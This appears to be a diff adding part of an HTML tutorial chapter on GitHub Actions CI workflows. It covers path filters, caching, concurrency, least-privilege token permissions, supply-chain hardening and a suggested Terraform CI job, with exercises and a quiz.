+<h3>assistant-service-ci.yml: a corpus path and a model cache</h3>
+<figure class="code"><figcaption>.github/workflows/assistant-service-ci.yml (trimmed)</figcaption>
+<pre><code class="language-yaml">on:
+  pull_request:
+    branches:
+      - main
+    paths:
+      - assistant-service/**
+      - tutorial/**            # the corpus: the retrieval eval runs against it
+      - .github/workflows/assistant-service-ci.yml
+  push:
+    branches:
+      - main
+    paths:
+      - assistant-service/**
+      - tutorial/**
+      - .github/workflows/assistant-service-ci.yml
+# …
+      - uses: actions/checkout@v4
+      - uses: actions/setup-java@v4
+        with:
+          distribution: 'temurin'
+          java-version: '25'
+          cache: 'maven'
+      # all-MiniLM-L6-v2 (~87 MB) and DJL's PyTorch natives (~200 MB): download once, then reuse
+      - name: Cache embedding model
+        uses: actions/cache@v4
+        with:
+          path: |
+            ~/.cache/assistant-service
+            ~/.djl.ai
+          key: embedding-model-all-MiniLM-L6-v2-djl-0.36.0
+      # No API key here on purpose: every test runs without Claude (the adapter test uses a local
+      # fake HTTP server; ClaudeLiveTest only runs when ANTHROPIC_LIVE_TEST=true).
+      # Testcontainers starts pgvector/pgvector:1.0.0-pg19 and apache/kafka:4.4.0 itself.
+      - name: Build, unit + integration tests, retrieval eval
+        run: mvn -ntp -B verify
+      - name: Upload JaCoCo coverage report
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: assistant-service-jacoco
+          path: assistant-service/target/site/jacoco/</code></pre></figure>
+<p>Two lessons. A path filter is about <em>what can change the result</em>, not just "the app's folder": the retrieval eval runs against the tutorial, so <code>tutorial/**</code> triggers it. And a hand-rolled <code>actions/cache</code> for the embedding model (~87 MB) and DJL's natives (~200 MB), with a key that names the model and library version, so bumping either invalidates it exactly when it should. No API key on purpose: every test runs without Claude; the one live test is opt-in.</p>
+
+<h3>frontend-react-ci.yml: two jobs chained with <code>needs</code></h3>
+<figure class="code"><figcaption>.github/workflows/frontend-react-ci.yml</figcaption>
+<pre><code class="language-yaml">name: CI - React Frontend
+
+on:
+  pull_request:
+    branches: [main]
+    paths:
+      - frontend/react/**
+      - .github/workflows/frontend-react-ci.yml
+  workflow_dispatch:
+
+concurrency:
+  group: frontend-react-ci-${{ github.ref }}
+  cancel-in-progress: true
+
+defaults:
+  run:
+    working-directory: ./frontend/react
+
+# Least privilege: the GITHUB_TOKEN of every job may only read the repo.
+permissions:
+  contents: read
+
+jobs:
+  build-and-test:
+    name: Build + unit tests (Vitest)
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-node@v4
+        with:
+          node-version-file: frontend/react/.nvmrc
+          cache: npm
+          cache-dependency-path: frontend/react/package-lock.json
+      - run: npm ci
+      - name: Build
+        run: npm run build
+      - name: Unit &amp; component tests with coverage
+        run: npm run coverage
+      - name: Upload coverage report
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: react-coverage
+          path: frontend/react/coverage
+          retention-days: 7
+
+  e2e:
+    name: E2E smoke (Playwright, mocked backend)
+    runs-on: ubuntu-latest
+    needs: build-and-test
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-node@v4
+        with:
+          node-version-file: frontend/react/.nvmrc
+          cache: npm
+          cache-dependency-path: frontend/react/package-lock.json
+      - run: npm ci
+      - name: Install Chromium
+        run: npx playwright install --with-deps chromium
+      - name: Run Playwright (mocked specs only; @fullstack is excluded)
+        run: npm run e2e
+      - name: Upload Playwright report
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: playwright-report
+          path: frontend/react/playwright-report
+          retention-days: 7</code></pre></figure>
+<ul>
+<li><strong><code>node-version-file: frontend/react/.nvmrc</code></strong>: the file says <code>24</code>. Your laptop (via nvm) and CI read the same file, so they can't drift.</li>
+<li><strong><code>cache: npm</code></strong> caches <code>~/.npm</code> (the download cache), <em>not</em> <code>node_modules</code>. <code>npm ci</code> still installs from scratch, exactly as the lockfile says, just without re-downloading. A cached <code>node_modules</code> is how "works in CI, broken on a fresh clone" bugs are born.</li>
+<li><strong><code>concurrency</code> with <code>cancel-in-progress</code></strong>: push three commits in a minute and only the newest run survives.</li>
+<li><strong><code>needs: build-and-test</code></strong>: Playwright only spends a minute installing Chromium if the unit tests passed.</li>
+<li>The Playwright specs here are the <em>mocked</em> ones (<code>page.route()</code>); the <code>@fullstack</code> spec is excluded. Real-backend journeys are <code>e2e.yml</code>'s job.</li>
+</ul>
+
+<h3>frontend-react-cd.yml: switched off, but safe to switch on</h3>
+<p>Same Slack-and-Beanstalk shape as the backend CD, with <code>if: false</code> on the job (inherited from the original course: the React app was never deployed this way), a "build and test before shipping" step, the same injection fix, and a Docker build instead of Jib, because a React app isn't a JVM:</p>
+<figure class="code"><figcaption>.ci/build-publish.sh</figcaption>
+<pre><code class="language-bash">: "${USERNAME:?USERNAME not set or empty}"
+: "${REPO:?REPO not set or empty}"
+: "${TAG:?TAG not set or empty}"
+
+docker buildx create --use
+
+docker buildx build \
+    --platform=linux/amd64,linux/arm64 \
+    -t "${USERNAME}/${REPO}:${TAG}" \
+    -t "${USERNAME}/${REPO}:latest" \
+    "${@:2}" \
+    --push \
+    "$1"</code></pre></figure>
+<p><code>: "${USERNAME:?…}"</code> is a bash idiom that fails immediately with a message if the variable is empty. <code>buildx</code> builds both architectures and pushes a <code>latest</code> tag next to the build number. In this course the React app's real deployment target is the S3 static site from <a href="14-react-testing-deploy.html">Chapter 14</a>'s Terraform module.</p>
+
+<h3>frontend-angular-ci.yml: one job, four stages, and the one that actually ran</h3>
+<figure class="code"><figcaption>.github/workflows/frontend-angular-ci.yml (triggers and settings; steps: npm ci, build, test, Playwright, upload on failure)</figcaption>
+<pre><code class="language-yaml">on:
+  push:
+    paths:
+      - 'frontend/angular/**'
+      - '.github/workflows/frontend-angular-ci.yml'
+  pull_request:
+    paths:
+      - 'frontend/angular/**'
+      - '.github/workflows/frontend-angular-ci.yml'
+  workflow_dispatch:
+
+concurrency:
+  group: frontend-angular-${{ github.ref }}
+  cancel-in-progress: true
+
+defaults:
+  run:
+    working-directory: frontend/angular
+
+# Least privilege: the GITHUB_TOKEN of every job may only read the repo.
+permissions:
+  contents: read
+
+jobs:
+  build-and-test:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20</code></pre></figure>
+<p>Same ideas, different trade-offs: one job instead of two (simpler, one <code>npm ci</code>, no parallelism), a <code>timeout-minutes: 20</code> (so a hung browser can't burn six hours, GitHub's default job limit), and the Playwright report uploaded only <code>if: failure()</code>.</p>
+<div class="callout warn"><p class="t">Gotcha: <code>push</code> on every branch + <code>pull_request</code> = double runs</p><p>This workflow triggers on push to <em>any</em> branch and on <code>pull_request</code>. Open a PR from a branch in the same repo and every commit runs twice: once for the push (<code>github.ref = refs/heads/your-branch</code>) and once for the PR (<code>refs/pull/42/merge</code>). The concurrency group doesn't dedupe them because the refs differ. The usual fix is <code>push: branches: [main]</code> plus <code>pull_request</code>, which is what notification-service-ci does. It's also why this is the only workflow that has run on GitHub so far: pushing the upgrade branch triggered it and nothing else.</p></div>
+
+<h3>rust-ci.yml: a pinned toolchain and a smarter cache</h3>
+<figure class="code"><figcaption>.github/workflows/rust-ci.yml</figcaption>
+<pre><code class="language-yaml">name: CI - Rust event pipeline
+
+on:
+  pull_request:
+    branches:
+      - main
+    paths:
+      - rust/**
+      - .github/workflows/rust-ci.yml
+  push:
+    branches:
+      - main
+    paths:
+      - rust/**
+      - .github/workflows/rust-ci.yml
+
+env:
+  CARGO_TERM_COLOR: always
+  # CI builds from scratch every time: incremental compilation only costs disk.
+  CARGO_INCREMENTAL: 0
+
+jobs:
+  check:
+    runs-on: ubuntu-latest
+    defaults:
+      run:
+        working-directory: ./rust
+    steps:
+      - uses: actions/checkout@v4
+      # rustup is preinstalled on the runner; it reads rust/rust-toolchain.toml
+      # and installs the pinned version + rustfmt, clippy and the wasm32 target.
+      - name: Install pinned toolchain
+        run: rustup show active-toolchain || rustup toolchain install
+      - uses: Swatinem/rust-cache@v2
+        with:
+          workspaces: rust
+      - name: Format
+        run: cargo fmt --all --check
+      - name: Clippy (all crates, tests, benches)
+        run: cargo clippy --workspace --all-targets -- -D warnings
+      - name: Clippy (dashboard for WASM)
+        run: cargo clippy -p analytics-dashboard --target wasm32-unknown-unknown --features web -- -D warnings
+      # The Kafka test starts apache/kafka with testcontainers: Docker is
+      # available on ubuntu-latest, so no service containers are needed.
+      - name: Test
+        run: cargo test --workspace
+      - name: Benches compile
+        run: cargo bench --workspace --no-run</code></pre></figure>
+<ul>
+<li><strong><code>rust-toolchain.toml</code></strong> pins rustc 1.100.1 with rustfmt, clippy and the wasm32 target; rustup on the runner reads it, so there's no toolchain action at all.</li>
+<li><strong><code>Swatinem/rust-cache@v2</code></strong> caches <code>~/.cargo</code> and the <code>target/</code> directory, keyed on the lockfile and toolchain, and prunes it so it doesn't grow forever. Rust builds are the slowest in the repo, and this is where caching pays most.</li>
+<li><strong><code>CARGO_INCREMENTAL: 0</code></strong>: incremental compilation helps when you rebuild the same tree many times; CI builds once, so it only costs disk and cache size.</li>
+<li><strong>Fail fast inside the job</strong>: <code>cargo fmt --check</code> (seconds) before clippy with <code>-D warnings</code> (warnings are errors) before tests before compiling benches.</li>
+<li><strong>No <code>permissions</code> block.</strong> Every other workflow has one; this one fell through the cracks, so its token gets whatever the repository default is. That's the next exercise.</li>
+</ul>
+<div class="exercise"><p class="t">Close the least-privilege gap</p><p>Make <code>rust-ci.yml</code> consistent with the others, and say how you'd stop this from happening again.</p>
+<details><summary>Hint</summary><p>It only checks out code and runs cargo. What does it need the token for?</p></details>
+<details><summary>Solution</summary>
+<pre><code class="language-yaml">env:
+  CARGO_TERM_COLOR: always
+  CARGO_INCREMENTAL: 0
+
+# Least privilege: the GITHUB_TOKEN of every job may only read the repo.
+permissions:
+  contents: read
+
+jobs:
+  check:
+    # ...unchanged</code></pre>
+<p><code>actions/checkout</code> needs <code>contents: read</code> and nothing else does. To stop it recurring: set the repository (or organisation) default for workflow permissions to read-only in <em>Settings → Actions → General</em>, so a forgotten block fails safe; and add a linter such as actionlint, or a small script, to CI that flags workflows without <code>permissions</code>.</p></details></div>
+
+<h3>e2e.yml</h3>
+<p>Walked through in <a href="20-e2e.html">Chapter 20</a>. What makes it different: the widest path filter (every app on the journey), <code>-DskipTests package</code> because each app's own CI already ran its tests, a hand-rolled Playwright browser cache keyed on <code>e2e-tests/pom.xml</code>, a 30-minute timeout, and evidence uploaded only on failure.</p>
+<div class="callout vim"><p class="t">In nvim</p><ul>
+<li><kbd>Space</kbd><kbd>e</kbd> opens neo-tree; walk to <code>.github/workflows/</code> to see all nine files</li>
+<li><kbd>Space</kbd><kbd>s</kbd><kbd>g</kbd> and search <code>permissions:</code> to compare every workflow at once; the one that's missing stands out</li>
+<li>Enable <code>lang.yaml</code> in <code>:LazyExtras</code>: the YAML language server validates against the GitHub Actions schema, and <kbd>K</kbd> on a key like <code>concurrency</code> shows its docs</li>
+<li><kbd>Space</kbd><kbd>|</kbd> to put <code>backend-ci.yml</code> and <code>notification-service-ci.yml</code> side by side, <kbd>Ctrl</kbd>+<kbd>h</kbd>/<kbd>Ctrl</kbd>+<kbd>l</kbd> to hop</li>
+</ul></div>
+
+<h2 id="path-filters">Path filters, required checks and concurrency</h2>
+<figure class="diagram">
+<svg viewBox="0 0 760 300" role="img" aria-label="Which folder wakes which workflow: backend to backend-ci, backend-cd and e2e; notification-service to notification-service-ci and e2e; assistant-service and tutorial to assistant-service-ci; frontend/react to frontend-react-ci, frontend-react-cd and e2e; frontend/angular to frontend-angular-ci; rust to rust-ci; e2e-tests and docker/postgres to e2e; infra/terraform to nothing yet.">
+  <defs>
+    <marker id="g24e" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" fill="currentColor"/></marker>
+    <marker id="g24f" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0 0L10 5L0 10z" fill="#ff7a1a"/></marker>
+  </defs>
+  <text class="ttl" x="20" y="22">folder changed</text>
+  <text class="ttl" x="500" y="22">workflow</text>
+  <rect class="box" x="20" y="34" width="190" height="24" rx="6"/><text class="lbl" x="30" y="51">backend/**</text>
+  <rect class="box" x="20" y="64" width="190" height="24" rx="6"/><text class="lbl" x="30" y="81">notification-service/**</text>
+  <rect class="box" x="20" y="94" width="190" height="24" rx="6"/><text class="lbl" x="30" y="111">assistant-service/**, tutorial/**</text>
+  <rect class="box" x="20" y="124" width="190" height="24" rx="6"/><text class="lbl" x="30" y="141">frontend/react/**</text>
+  <rect class="box" x="20" y="154" width="190" height="24" rx="6"/><text class="lbl" x="30" y="171">frontend/angular/**</text>
+  <rect class="box" x="20" y="184" width="190" height="24" rx="6"/><text class="lbl" x="30" y="201">rust/**</text>
+  <rect class="box" x="20" y="214" width="190" height="24" rx="6"/><text class="lbl" x="30" y="231">e2e-tests/**, docker/postgres/**</text>
+  <rect class="box" x="20" y="250" width="190" height="24" rx="6" stroke-dasharray="4 3"/><text class="lbl" x="30" y="267">infra/terraform/**</text>
+  <rect class="box sky" x="500" y="34" width="220" height="24" rx="6"/><text class="lbl" x="510" y="51">backend-ci · backend-cd (main)</text>
+  <rect class="box sky" x="500" y="64" width="220" height="24" rx="6"/><text class="lbl" x="510" y="81">notification-service-ci</text>
+  <rect class="box sky" x="500" y="94" width="220" height="24" rx="6"/><text class="lbl" x="510" y="111">assistant-service-ci</text>
+  <rect class="box sky" x="500" y="124" width="220" height="24" rx="6"/><text class="lbl" x="510" y="141">frontend-react-ci · -cd (off)</text>
+  <rect class="box sky" x="500" y="154" width="220" height="24" rx="6"/><text class="lbl" x="510" y="171">frontend-angular-ci</text>
+  <rect class="box sky" x="500" y="184" width="220" height="24" rx="6"/><text class="lbl" x="510" y="201">rust-ci</text>
+  <rect class="box hl" x="500" y="214" width="220" height="24" rx="6"/><text class="lbl" x="510" y="231">e2e (full stack)</text>
+  <rect class="box" x="500" y="250" width="220" height="24" rx="6" stroke-dasharray="4 3"/><text class="lbl" x="510" y="267">terraform-ci (suggested below)</text>
+  <line class="ln" x1="210" y1="46" x2="496" y2="46" marker-end="url(#g24e)"/>
+  <line class="ln" x1="210" y1="76" x2="496" y2="76" marker-end="url(#g24e)"/>
+  <line class="ln" x1="210" y1="106" x2="496" y2="106" marker-end="url(#g24e)"/>
+  <line class="ln" x1="210" y1="136" x2="496" y2="136" marker-end="url(#g24e)"/>
+  <line class="ln" x1="210" y1="166" x2="496" y2="166" marker-end="url(#g24e)"/>
+  <line class="ln" x1="210" y1="196" x2="496" y2="196" marker-end="url(#g24e)"/>
+  <line class="ln" x1="210" y1="226" x2="496" y2="226" marker-end="url(#g24e)"/>
+  <line class="ln dash" x1="210" y1="262" x2="496" y2="262" marker-end="url(#g24e)"/>
+  <path class="ln acc" d="M210 50C330 60 380 200 496 222" fill="none" marker-end="url(#g24f)"/>
+  <path class="ln acc" d="M210 80C330 90 390 205 496 224" fill="none" marker-end="url(#g24f)"/>
+  <path class="ln acc" d="M210 140C330 150 400 215 496 228" fill="none" marker-end="url(#g24f)"/>
+  <text class="sm acc" x="330" y="296">orange: "also wakes e2e"</text>
+</svg>
+<figcaption>Each folder wakes its own workflow; the full-stack E2E listens to every app on the user journey (orange). Angular isn't on that list because the E2E suite drives the React build. Infrastructure has no pipeline yet; we suggest one below.</figcaption>
+</figure>
+<p>Path filters are glob patterns (<code>**</code> matches across directories). A workflow with only <code>paths:</code> triggers when <em>any</em> changed file matches; <code>paths-ignore:</code> is the inverse, and you can't use both for the same event. For a <code>pull_request</code> the comparison is against the base branch, so a PR that touched <code>backend/</code> in its first commit keeps triggering backend-ci on every later commit.</p>
+<div class="callout warn"><p class="t">Gotcha: path filters and required status checks</p><p>Mark a path-filtered workflow as a <em>required</em> check in branch protection, and a PR that doesn't touch its paths never runs it: the check waits for a status that will never come, and the PR can't merge. Common fixes: don't make path-filtered workflows required; or use one always-running workflow that decides inside which jobs to run (a "changes" job using a paths-filter action, with skipped jobs counting as passed); or a tiny always-running "gate" job that depends on the others.</p></div>
+<p><strong>Concurrency</strong> groups runs by a key; with <code>cancel-in-progress: true</code>, a new run cancels the older one in the same group. Keyed on <code>github.ref</code>, each branch and PR has its own lane. Use it for CI, where only the newest commit matters. For deployments, use a concurrency group <em>without</em> cancel-in-progress: you want deploys queued, never killed halfway.</p>
+<div class="exercise"><p class="t">Write a path filter</p><p>You're adding <code>terraform-ci.yml</code> for <code>infra/terraform/</code>. It should run on PRs into <code>main</code> and pushes to <code>main</code> when any Terraform file changes or when the workflow itself changes, but not when someone only edits a <code>README.md</code> inside <code>infra/</code>. Write the <code>on:</code> block.</p>
+<details><summary>Hint</summary><p>You can't mix <code>paths</code> and <code>paths-ignore</code> for one event, but <code>paths</code> accepts negative patterns starting with <code>!</code>; order matters, later patterns win.</p></details>
+<details><summary>Solution</summary>
+<pre><code class="language-yaml">on:
+  pull_request:
+    branches: [main]
+    paths:
+      - 'infra/terraform/**'
+      - '!infra/terraform/**/*.md'
+      - '.github/workflows/terraform-ci.yml'
+  push:
+    branches: [main]
+    paths:
+      - 'infra/terraform/**'
+      - '!infra/terraform/**/*.md'
+      - '.github/workflows/terraform-ci.yml'</code></pre>
+<p>The negative pattern comes after the positive one, so a change to only Markdown files matches nothing. Quote patterns that start with <code>!</code> or <code>*</code>: in YAML an unquoted leading <code>*</code> is an alias and <code>!</code> is a tag. And listing the workflow file itself means "changing the pipeline tests the pipeline".</p></details></div>
+<div class="quiz" data-answer="c">
+<p class="q">You make <code>rust-ci</code> a required check on <code>main</code>. A PR changes only <code>frontend/react/src/App.jsx</code>. What happens?</p>
+<div class="opts">
+<button data-k="a" type="button">rust-ci runs anyway because required checks ignore path filters</button>
+<button data-k="b" type="button">The check is skipped and counts as passed</button>
+<button data-k="c" type="button">The workflow never triggers, the required check stays "expected", and the PR is blocked</button>
+</div>
+<p class="explain">A workflow filtered out by <code>paths</code> doesn't run at all, so it never reports a status; branch protection keeps waiting. (A <em>job</em> skipped by an <code>if:</code> inside a workflow that did run does count as passing, which is why the "changes job" pattern works.)</p>
+</div>
+
+<h2 id="caching">Caching: downloads yes, results no</h2>
+<div class="scroll"><table class="stack">
+<thead><tr><th>Workflow</th><th>Mechanism</th><th>What's cached</th><th>Key</th></tr></thead>
+<tbody>
+<tr><td>backend, notification, assistant, e2e</td><td><code>setup-java</code> <code>cache: 'maven'</code></td><td><code>~/.m2/repository</code></td><td>hash of all <code>pom.xml</code> files</td></tr>
+<tr><td>React, Angular, e2e</td><td><code>setup-node</code> <code>cache: npm</code></td><td><code>~/.npm</code> (not <code>node_modules</code>)</td><td>hash of <code>cache-dependency-path</code> lockfile</td></tr>
+<tr><td>rust</td><td><code>Swatinem/rust-cache@v2</code></td><td><code>~/.cargo</code> registry + <code>target/</code></td><td>lockfile, toolchain, job</td></tr>
+<tr><td>e2e</td><td><code>actions/cache@v4</code></td><td><code>~/.cache/ms-playwright</code></td><td><code>runner.os</code> + hash of <code>e2e-tests/pom.xml</code></td></tr>
+<tr><td>assistant</td><td><code>actions/cache@v4</code></td><td>embedding model + DJL natives</td><td>model and DJL version in the key string</td></tr>
+</tbody></table></div>
+<p>How a cache works: at the start, the action looks for an exact key match and restores it; at the end of a successful job, if there was no exact hit, it saves the directory under that key. Caches are scoped per branch with fallback to the default branch, so a PR can reuse <code>main</code>'s cache but can't poison it. Keys should include everything that changes the content (OS, tool version, lockfile hash), and nothing that changes every run (timestamps), or you'll never get a hit.</p>
+<div class="callout shortcut"><p class="t">Shortcut</p><p>Before hand-rolling <code>actions/cache</code>, check whether the setup action already caches for you: <code>setup-java</code>, <code>setup-node</code>, <code>setup-python</code> and <code>setup-go</code> all take a <code>cache:</code> input that picks the right path and key. One line instead of eight.</p></div>
+<div class="callout senior"><p class="t">Senior's note: measure before you cache</p><p>Every run's log shows how long each step took. Before adding a cache, look: if restoring a 1 GB cache takes 40 seconds and downloading took 30, you've made CI slower. Cache what's slow to fetch or build and cheap to restore (Maven repositories, Cargo builds, browsers), and remember the repository has a cache storage limit: old entries get evicted, so a cache you add for a rarely-run job may simply never be there when it runs.</p></div>
+<div class="exercise"><p class="t">Add a cache</p><p>The React workflow's <code>e2e</code> job runs <code>npx playwright install --with-deps chromium</code> every time. Cache the browser download, keyed so a Playwright upgrade invalidates it. Careful: <code>--with-deps</code> also installs OS packages, which aren't in the cache.</p>
+<details><summary>Hint</summary><p>Playwright stores browsers in <code>~/.cache/ms-playwright</code> on Linux. The Playwright version lives in <code>frontend/react/package-lock.json</code>. On a cache hit you still need the system libraries: <code>npx playwright install-deps chromium</code>.</p></details>
+<details><summary>Solution</summary>
+<pre><code class="language-yaml">      - run: npm ci
+      - name: Cache Playwright browsers
+        id: pw-cache
+        uses: actions/cache@v4
+        with:
+          path: ~/.cache/ms-playwright
+          key: playwright-${{ runner.os }}-${{ hashFiles('frontend/react/package-lock.json') }}
+      - name: Install Chromium
+        if: steps.pw-cache.outputs.cache-hit != 'true'
+        run: npx playwright install --with-deps chromium
+      - name: Install Chromium system dependencies (cache hit)
+        if: steps.pw-cache.outputs.cache-hit == 'true'
+        run: npx playwright install-deps chromium</code></pre>
+<p>Keying on the whole lockfile is slightly over-eager (any dependency bump re-downloads the browser), but it's simple and always correct. A tighter key would extract the exact Playwright version first. Same pattern as e2e.yml's cache, which keys on its pom for the same reason.</p></details></div>
+<div class="callout vim"><p class="t">In nvim</p><ul>
+<li>In <code>frontend-react-ci.yml</code>, <kbd>/</kbd><code>playwright install</code> to land on the step, then <kbd>O</kbd> to open a line above for the cache step</li>
+<li><kbd>V</kbd> over the new step and <kbd>=</kbd> won't fix YAML; use <kbd>&gt;</kbd> / <kbd>&lt;</kbd> and watch the yamlls diagnostics (<kbd>]</kbd><kbd>d</kbd>) instead</li>
+<li><kbd>Space</kbd><kbd>c</kbd><kbd>f</kbd> formats the file with the YAML formatter if you have one configured: a quick way to catch a stray tab</li>
+</ul></div>
+
+<h2 id="hardening">Least privilege, supply chain and matrices</h2>
+<h3>Permissions, properly</h3>
+<p>Our pattern, in every workflow but one: <code>permissions: contents: read</code> at the top, widened per job with a comment (<code>contents: write</code> for the tag-bump commit). Other scopes you'll meet: <code>pull-requests: write</code> (comment on a PR), <code>packages: write</code> (push to GHCR), <code>id-token: write</code> (OIDC to a cloud), <code>checks: write</code> (test reporters). Setting any scope sets every unlisted scope to none. A job that only builds and tests never needs more than read.</p>
+<h3>Supply chain</h3>
+<ul>
+<li><strong>Actions are code you run with your token.</strong> <code>uses: einaregilsson/beanstalk-deploy@v21</code> trusts whoever controls that tag today. Pinning to a full commit SHA (<code>@&lt;40-hex-sha&gt; # v21</code>) makes it immutable; a tool like Dependabot (<code>package-ecosystem: github-actions</code>) then proposes bumps as reviewable PRs. Neither is set up in this repo yet; for third-party actions that touch secrets, it's the first thing I'd add.</li>
+<li><strong>Keep action majors current.</strong> The one real run so far printed this annotation: <em>"Node.js 20 is deprecated. The following actions target Node.js 20 but are being forced to run on Node.js 24: actions/checkout@v4, actions/setup-node@v4."</em> Still green, but that's GitHub telling you to bump to the next major of those actions when you can. Read your run annotations.</li>
+<li><strong>Know what a tag really is.</strong> A tag like <code>v4</code> is just a movable pointer. In March 2025 the popular <code>tj-actions/changed-files</code> action was compromised, and its existing version tags were repointed at a malicious commit that dumped CI secrets into build logs. Every workflow that referenced it by tag ran the attacker's code on its next run; workflows pinned to a commit SHA didn't.</li>
+<li><strong>Lockfiles and reproducible installs</strong>: <code>npm ci</code>, <code>Cargo.lock</code>, Maven's pinned versions (via the Boot BOM). CI should install exactly what was reviewed.</li>
+<li><strong>Short-lived credentials</strong> (OIDC) over stored cloud keys, as in the senior's note above.</li>
+</ul>
+<div class="callout fact"><p class="t">Fun fact</p><p>Run <code>python3 -c "import yaml; print(yaml.safe_load('on: push'))"</code> and you get <code>{True: 'push'}</code>. PyYAML follows YAML 1.1, where <code>on</code>, <code>yes</code> and <code>no</code> are booleans (the same rule that famously turns the country code <code>NO</code> for Norway into <code>false</code>). GitHub's own parser treats <code>on:</code> as the key you meant, but any tool that reads your workflows with a YAML 1.1 library sees <code>True</code>. Our checkpoint script below has to look up <code>d.get(True)</code> for exactly this reason.</p></div>
+<div class="callout fact"><p class="t">Fun fact</p><p>The <code>GITHUB_TOKEN</code> expires when the job finishes (or after 24 hours at most), and pushes made with it deliberately don't trigger new workflow runs. That's why backend-cd's tag-bump commit doesn't start another deploy, quite apart from the path filter: GitHub built in a guard against workflows triggering themselves forever.</p></div>
+<h3>Matrix builds (ideas, not in the repo)</h3>
+<p>A <code>strategy.matrix</code> runs one job definition many times with different values, in parallel. We don't need one today: each app targets one runtime. Two places it would earn its keep:</p>
+<figure class="code"><figcaption>Suggestion: run the mocked Playwright specs in three engines (not in the repo)</figcaption>
+<pre><code class="language-yaml">  e2e:
+    needs: build-and-test
+    runs-on: ubuntu-latest
+    strategy:
+      fail-fast: false          # let every browser finish, so you see all failures at once
+      matrix:
+        browser: [chromium, firefox, webkit]
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-node@v4
+        with:
+          node-version-file: frontend/react/.nvmrc
+          cache: npm
+          cache-dependency-path: frontend/react/package-lock.json
+      - run: npm ci
+      - run: npx playwright install --with-deps ${{ matrix.browser }}
+      - run: npx playwright test --project=${{ matrix.browser }}</code></pre></figure>
+<p>That needs matching <code>projects</code> in <code>playwright.config.js</code> (today it only defines Chromium), and <code>matrix.browser</code> is safe in <code>run:</code> because <em>we</em> wrote the values. The second idea is the Terraform job below, with one matrix entry per module.</p>
+
+<h2 id="terraform-ci">A Terraform CI job (a suggestion)</h2>
+<p>Every app has a pipeline; the infrastructure doesn't. Yet <code>infra/terraform</code> has exactly the kind of checks CI loves: formatting, validation and fast <code>terraform test</code> unit tests with mock providers (the network, rds, s3 and iam modules each have a <code>tests/unit.tftest.hcl</code>; rds also has an <code>integration.tftest.hcl</code> that needs LocalStack; and <code>stack/tests/optional_services.tftest.hcl</code> holds five more mocked runs, 19 in all, which <code>infra/scripts/test.sh</code> runs and you'd add as one more job with <code>working-directory: infra/terraform/stack</code>). This workflow is <strong>not in the repo</strong>; it's what I'd add, written to match the conventions above:</p>
+<figure class="code"><figcaption>Suggestion: .github/workflows/terraform-ci.yml (not in the repo)</figcaption>
+<pre><code class="language-yaml">name: CI - Terraform
+
+on:
+  pull_request:
+    branches: [main]
+    paths:
+      - 'infra/terraform/**'
+      - '.github/workflows/terraform-ci.yml'
+  push:
+    branches: [main]
+    paths:
+      - 'infra/terraform/**'
+      - '.github/workflows/terraform-ci.yml'
+
+permissions:
+  contents: read
+
+concurrency:
+  group: terraform-ci-${{ github.ref }}
+  cancel-in-progress: true
+
+jobs:
+  fmt:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - uses: hashicorp/setup-terraform@v3
+        with:
+          terraform_version: 1.15.x
+      - name: Format
+        run: terraform fmt -check -recursive infra/terraform
+
+  test:
+    needs: fmt
+    runs-on: ubuntu-latest
+    strategy:
+      fail-fast: false
+      matrix:
+        module: [network, rds, s3, iam]
+    defaults:
+      run:
+        working-directory: infra/terraform/modules/${{ matrix.module }}
+    steps:
+      - uses: actions/checkout@v4
+      - uses: hashicorp/setup-terraform@v3
+        with:
+          terraform_version: 1.15.x
+      - run: terraform init -backend=false -input=false
+      - run: terraform validate
+      # unit tests only: mock providers, no AWS, no LocalStack, no secrets
+      - run: terraform test -filter=tests/unit.tftest.hcl
+
+  validate-root:
+    needs: fmt
+    runs-on: ubuntu-latest
+    defaults:
+      run:
+        working-directory: infra/terraform/envs/localstack
+    steps:
+      - uses: actions/checkout@v4
+      - uses: hashicorp/setup-terraform@v3
+        with:
+          terraform_version: 1.15.x
+      - run: terraform init -backend=false -input=false
+      - run: terraform validate</code></pre></figure>
+<ul>
+<li><strong><code>fmt</code> first</strong>, alone: it takes seconds and is the most common failure. The matrix only starts if it passes.</li>
+<li><strong>A matrix over modules</strong>: four parallel jobs, and a failure names the module. <code>fail-fast: false</code> so one broken module doesn't hide the others.</li>
+<li><strong><code>-backend=false</code></strong>: validation and mock-provider tests need provider plugins, not state.</li>
+<li><strong>No plan or apply here.</strong> A <code>plan</code> against LocalStack in CI would need the LocalStack auth token as a secret, which forked PRs don't get, plus a running LocalStack service; a plan against real AWS needs credentials (OIDC again). Both are reasonable next steps on <code>push</code> to <code>main</code>, never on untrusted PRs.</li>
+</ul>
+<div class="callout tf"><p class="t">Terraform: what this adds</p><p>Nothing to the infrastructure, and that's the point: the pipeline proves the configuration is formatted, valid and behaves as its tests describe, before anyone runs <code>apply</code>. Locally the same three commands (<code>terraform fmt -check -recursive</code>, <code>terraform validate</code>, <code>terraform test</code>) are what Chapter 8 taught you.</p></div>
+
+<h2 id="protection">Branch protection and preview environments</h2>
+<h3>Protect main</h3>
+<p>CI only protects you if a red check actually blocks the merge. In <em>Settings → Branches</em> (or the newer <em>Rules → Rulesets</em>) for <code>main</code>:</p>
+<ul>
+<li><strong>Require a pull request</strong> before merging, with at least one approval, and dismiss stale approvals when new commits are pushed.</li>
+<li><strong>Require status checks to pass</strong>, and require branches to be up to date before merging, so the checks ran against what will actually land. Mind the path-filter gotcha when choosing which checks are required.</li>
+<li><strong>Block force pushes and deletions</strong>; optionally require linear history if you squash-merge.</li>
+<li><strong>Don't let admins bypass</strong> by default. The rule you skip "just this once" is the one that would have caught it.</li>
+</ul>
